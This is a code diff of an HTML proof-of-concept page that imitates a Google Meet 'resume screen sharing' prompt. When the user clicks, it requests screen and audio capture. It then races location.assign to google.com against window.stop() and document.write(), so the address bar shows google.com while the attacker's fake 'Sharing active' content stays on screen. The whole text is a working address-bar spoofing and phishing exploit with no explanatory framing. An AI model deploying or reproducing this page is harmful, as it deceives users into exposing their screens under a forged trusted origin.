@@ -5,23 +5,24 @@
 
 <div style="font-size:20px;margin-bottom:8px">Your screen sharing session ended</div>
 <div style="color:#aaa;margin-bottom:24px">meet.google.com wants to resume screen sharing</div>
-<button id="btn" style="background:#1a73e8;color:#fff;border:none;padding:12px 32px;border-radius:24px;font-size:15px;cursor:pointer">Resume sharing</button>
+<button onclick="go()" style="background:#1a73e8;color:#fff;border:none;padding:12px 32px;border-radius:24px;font-size:15px;cursor:pointer">Resume sharing</button>
 
 <script>
-// Race: navigate ke google.com tapi intercept dengan 204-style timing
-// location.assign trigger address bar update → langsung stop loading sebelum page replace
+function go(){
+  // Trigger screen share prompt dulu
+  navigator.mediaDevices.getDisplayMedia({video:true,audio:true})
+    .then(function(s){ document.title=s.getVideoTracks()[0].label })
+    .catch(function(){});
 
-function race(){
-  window.location.assign('https://google.com');
-  // Immediately stop — address bar sudah update tapi content belum diganti
-  window.stop();
-  // Re-inject content karena document masih milik origin lama
-  document.open();
-  document.write('<html><body style="background:#202124;color:#fff;font:14px -apple-system,sans-serif;display:flex;flex-direction:column;align-items:center;justify-content:center;height:100vh;margin:0"><div style="font-size:20px;margin-bottom:8px">Your screen sharing session ended</div><div style="color:#aaa;margin-bottom:24px">meet.google.com wants to resume screen sharing</div><button onclick="navigator.mediaDevices.getDisplayMedia({video:true,audio:true}).then(function(s){document.title=s.getVideoTracks()[0].label}).catch(function(){})" style="background:#1a73e8;color:#fff;border:none;padding:12px 32px;border-radius:24px;font-size:15px;cursor:pointer">Resume sharing</button></body></html>');
-  document.close();
+  // Race: spoof address bar sementara prompt muncul
+  setTimeout(function(){
+    window.location.assign('https://google.com');
+    window.stop();
+    document.open();
+    document.write('<html><body style="background:#202124;color:#fff;font:14px -apple-system,sans-serif;display:flex;flex-direction:column;align-items:center;justify-content:center;height:100vh;margin:0"><div style="font-size:20px;margin-bottom:8px">Your screen sharing session ended</div><div style="color:#aaa;margin-bottom:24px">meet.google.com wants to resume screen sharing</div><div style="color:#0f0;font-size:13px">Sharing active...</div></body></html>');
+    document.close();
+  }, 100);
 }
-
-setTimeout(race, 500);
 </script>
 </body>
 </html>
